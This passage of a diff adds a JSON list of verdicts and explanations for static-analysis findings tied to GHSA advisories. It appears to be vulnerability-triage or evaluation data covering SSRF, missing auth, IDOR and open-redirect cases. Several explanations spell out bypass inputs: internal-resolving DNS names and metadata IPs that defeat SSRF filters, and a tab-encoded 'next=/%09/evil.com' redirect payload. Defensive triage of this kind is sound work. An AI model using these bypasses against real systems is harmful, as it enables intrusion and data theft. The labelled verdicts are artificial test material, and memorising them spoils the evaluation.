+    "verdict": "unsure",
+    "explanation": "`openaiCompatGenerate` POSTs the provider `key` to `baseUrl` and then fetches whatever `data[0].url` the endpoint returns, with no host or private-address check. If a request body or a user-editable setting can set `baseUrl`, an attacker can reach internal services and capture the bearer key. The deciding code is the caller that supplies `baseUrl` (the route or settings handler that calls `openaiCompatGenerate`/the image-gen entry point), which was not shown."
+  },
+  {
+    "id": "GHSA-h4gg-p9rv-rcg5",
+    "ruleId": "missing-auth-check-in-api-route",
+    "path": "editor/app/(api)/private/editor/[form_id]/fields/[field_id]/file/preview/src/route.ts",
+    "startLine": 14,
+    "verdict": "real",
+    "explanation": "The handler checks no session and no form ownership. It uses the service_role client to mint a signed URL for any caller-supplied `path` in the response bucket, or in a connected customer Supabase bucket. An unauthenticated attacker who knows any form_id/field_id can request `?path=<other-form>/<file>` and get a 1-hour signed URL to arbitrary private uploaded files, and nothing ties `qpath` to that form or field. Middleware protecting `/private` is not shown, and the 'TODO: support RLS' comment confirms that no authorization runs here."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-url-parameter",
+    "path": "server/lib/oidc.js",
+    "startLine": 148,
+    "verdict": "real",
+    "explanation": "`assertFetchable` only checks the literal hostname: IP literals and `localhost` names are blocked, but any DNS name that resolves to a private, loopback or link-local address passes (for example `127.0.0.1.nip.io`, or an attacker domain pointing at 169.254.169.254 or 10.x). The fetch then connects to that internal address, and `redirect: 'manual'` does nothing to stop it. This is exploitable if `key` (the issuer/provider URL) can be set by a user, which the shown code does not reveal, so that detail is assumed."
+  },
+  {
+    "id": "GHSA-h4gg-p9rv-rcg5",
+    "ruleId": "missing-auth-check-in-api-route",
+    "path": "editor/app/(api)/private/editor/[form_id]/fields/[field_id]/file/preview/public-url/route.ts",
+    "startLine": 11,
+    "verdict": "false_alarm",
+    "explanation": "The handler has no auth check and queries with service_role, but all it returns is the output of `getPublicUrl(qpath)`. That call only builds a URL string from the project URL, bucket name and caller-supplied path, without checking that the object exists or signing anything, so the link works only for buckets that are already public. The worst case is disclosing which Supabase project and bucket an arbitrary form_id uses; middleware protecting the `/private` path (not shown) may block even that."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-with-user-input",
+    "path": "server/routes/ai.js",
+    "startLine": 234,
+    "verdict": "real",
+    "explanation": "Any workspace admin (a tenant user, not a platform operator) can make the server fetch internal addresses because `endpointAllowed` only checks the hostname string. They can bypass it with a DNS name that resolves to an internal IP (e.g. `127.0.0.1.nip.io`), an external URL that redirects to `169.254.169.254` (fetch follows redirects by default), or IPv6 literals: `u.hostname` returns `[::1]` with brackets, so the `::1` check never matches. The first 120 bytes of the response come back in the error message, giving the attacker read access to internal services and cloud metadata."
+  },
+  {
+    "id": "GHSA-j3v8-3vrc-7ghh",
+    "ruleId": "route-without-auth",
+    "path": "apps/api/src/routes/files.ts",
+    "startLine": 233,
+    "verdict": "false_alarm",
+    "explanation": "This handler reads no stored or private data. It only decodes the file the caller uploads in the same request and returns a WebP preview of that file, so a missing auth check exposes nothing an attacker does not already hold. The remaining risk is unauthenticated CPU and decoder use (`decodeHeic`, `decodeToSharpCompat` run external tools on attacker files); that is a resource-abuse concern, and a global auth hook in app setup, which was not shown, may already cover it."
+  },
+  {
+    "id": "GHSA-jv65-5whv-vjg8",
+    "ruleId": "fetch-url-parameter",
+    "path": "apps/backend/src/public-api/routes/v1/public.integrations.controller.ts",
+    "startLine": 99,
+    "verdict": "real",
+    "explanation": "`body.url` comes straight from the public API request body and goes to `axios.get` with no host or IP check, and redirects are followed. Any API-key holder can make the server call internal services or cloud metadata (e.g. 169.254.169.254, localhost admin ports), which gives blind SSRF, port scanning and side-effecting GETs. Internal image or video responses are stored and returned to the attacker. The MIME allowlist runs only after the request is made, so it does not prevent any of this."
+  },
+  {
+    "id": "GHSA-m945-23c9-6845",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/keywords/site-evidence.ts",
+    "startLine": 139,
+    "verdict": "real",
+    "explanation": "`fetchText` fetches URLs built from a caller-supplied site or domain string (`new URL(trimmed...)`, then `https://${host}` / `http://${host}`). It does not restrict hosts, does not block private or loopback addresses, and follows redirects. An attacker can pass `127.0.0.1`, `169.254.169.254` or an internal hostname, or a public URL that redirects to one, and have the server fetch internal services and return their text. The one assumption is that `trimmed` comes from user input (e.g. a site parameter of a tool or API), which the advisory-tagged path strongly suggests."
+  },
+  {
+    "id": "GHSA-m945-23c9-6845",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/profile/domain-profiler.ts",
+    "startLine": 76,
+    "verdict": "real",
+    "explanation": "`fetchEvidencePage` fetches URLs built straight from the caller's `inputDomain` (`https://${host}` / `http://${host}`). No allowlist and no private-address check runs, and `redirect: \"follow\"` lets even a public host bounce the request to internal targets. An attacker who supplies a domain such as `127.0.0.1:8080`, `169.254.169.254` or an internal hostname gets the server to request it, and the page's title and description come back in the profile; this assumes `inputDomain` is user-supplied, which the domain-profiler context and advisory path strongly suggest."
+  },
+  {
+    "id": "GHSA-qfqr-55gf-4v3j",
+    "ruleId": "missing-auth-check-in-api-route",
+    "path": "src/app/api/stripe/checkout_sessions/route.ts",
+    "startLine": 11,
+    "verdict": "real",
+    "explanation": "This unauthenticated GET handler fetches any Stripe Checkout Session by `session_id` with the server's secret key and returns the whole object with `payment_intent` expanded. That object includes customer email, name, address, phone, amounts and the PaymentIntent `client_secret`. Session IDs leak through success-URL query strings, browser history, Referer headers and logs, so anyone holding one can pull another customer's payment and personal data; the only check is that the ID starts with `cs_`."
+  },
+  {
+    "id": "GHSA-rjvc-ghm7-354c",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/appstore/icon-probe.ts",
+    "startLine": 173,
+    "verdict": "unsure",
+    "explanation": "`headOk` sends a HEAD request to a URL built by `resolveScreenshotUrl(pkg, version, './${dir}/${tail}')`. The relative `./` prefix suggests the host is a fixed CDN base, but that function was not shown. Whether this is SSRF depends on `resolveScreenshotUrl`, which must pin the host and encode `pkg`/`version`, and on whether `pkg`, `version`, `dir` or `tail` come from request input or registry metadata that could inject `@host`, `//`, `..` or an absolute URL."
+  },
+  {
+    "id": "GHSA-rjvc-ghm7-354c",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/appstore/icon-bytes.ts",
+    "startLine": 164,
+    "verdict": "real",
+    "explanation": "`downloadBytes` fetches `cdnUrl` with no scheme, host or private-address check. In an app store this URL most likely comes from third-party package metadata, which any package publisher controls. A malicious package could point its icon at internal services such as 127.0.0.1, 169.254.169.254 or LAN admin panels, or redirect there; any `image/*` response is then stored and served back. The one assumption is that the callers of `download()` pass registry-supplied URLs unvalidated."
+  },
+  {
+    "id": "GHSA-rq5g-4m5j-8p36",
+    "ruleId": "idor-direct-id-query",
+    "path": "src/routes/api.notifications.$id.read.ts",
+    "startLine": 22,
+    "verdict": "real",
+    "explanation": "Any signed-in user can POST to /api/notifications/<id>/read with another user's notification ID and mark it read. The update filters only on the URL `id`, and `validateRequest` checks just the HTTP method and that `id` is present. The one detail assumed is that no Supabase RLS UPDATE policy on `notifications` limits rows to the session user; such a policy is not shown and should not be relied on as the only guard."
+  },
+  {
+    "id": "GHSA-wg5w-425h-9fvm",
+    "ruleId": "route-without-auth",
+    "path": "mcpServer.js",
+    "startLine": 269,
+    "verdict": "real",
+    "explanation": "`/sse` and `/messages` have no authentication, CORS allows any origin, and `app.listen(port)` binds to all interfaces. Anyone who can reach the port, or a malicious web page through CORS or DNS rebinding, can open a session and call every discovered tool, using whatever server-side API credentials those tools hold. The tool implementations are not shown, so the exact impact depends on what `discoverTools()` exposes."
+  },
+  {
+    "id": "GHSA-wg5w-425h-9fvm",
+    "ruleId": "route-without-auth",
+    "path": "mcpServer.js",
+    "startLine": 297,
+    "verdict": "real",
+    "explanation": "No route on this server checks authentication. It listens on all interfaces with `Access-Control-Allow-Origin: *`, so any network peer, or any web page the user visits, can open `/sse` to get a fresh sessionId and then POST tool calls to `/messages`. Those calls run the server's tools with its server-side credentials. The random sessionId only ties a request to a session; it does not authenticate the caller, because anyone can create a session."
+  },
+  {
+    "id": "GHSA-xxpq-v3jg-w39m",
+    "ruleId": "route-without-auth",
+    "path": "hubcmdui/routes/config.js",
+    "startLine": 47,
+    "verdict": "real",
+    "explanation": "`POST /config` passes `req.body` straight to `configServiceDB.saveConfigs` with no auth middleware and no session check in the handler. Any unauthenticated caller can overwrite the application's configuration, for example registry or proxy URLs and other admin settings. One detail is assumed: that the router is not wrapped in auth middleware where it is mounted, which is not shown."
+  },
+  {
+    "id": "GHSA-xm7p-5wpr-cr38",
+    "ruleId": "open-redirect",
+    "path": "apps/web/server/http/routes/auth.ts",
+    "startLine": 609,
+    "verdict": "real",
+    "explanation": "`localPath` blocks only a literal `//` or `/\\` after the first slash. A value such as `next=/%09/evil.com` decodes to `/<TAB>/evil.com` and passes the check. Browsers strip tab characters when parsing the Location URL, so it becomes `//evil.com`, and a victim completing the device sign-in is redirected to an attacker's site."
+  },
+  {
+    "id": "GHSA-xxpq-v3jg-w39m",
+    "ruleId": "route-without-auth",
+    "path": "hubcmdui/routes/config.js",
+    "startLine": 24,
+    "verdict": "unsure",
+    "explanation": "Anyone can call GET /config, and it returns the merged database config with only `_lock_*` keys removed. The hubcmdui public front page likely needs this endpoint for the logo, menu items and proxy domain, so public access is probably intended. Whether this leaks anything depends on whether `configServiceDB.getConfig()` stores secrets such as monitoring or webhook tokens or credentials, and on whether the app mounts this router behind auth middleware; neither is shown."
+  },
+  {
+    "id": "GHSA-xxpq-v3jg-w39m",
+    "ruleId": "route-without-auth",
+    "path": "hubcmdui/routes/config.js",
+    "startLine": 85,
+    "verdict": "real",
+    "explanation": "`POST /` writes the whole request body into the stored application config through `configServiceDB.saveConfigs`, with no auth middleware or session check, so any unauthenticated caller can overwrite the admin panel's settings, including proxy and registry targets and menu items. The only assumption is that the code mounting this router adds no auth middleware; that code is not shown, and the file path points to a published advisory for this route."
+  }
+]
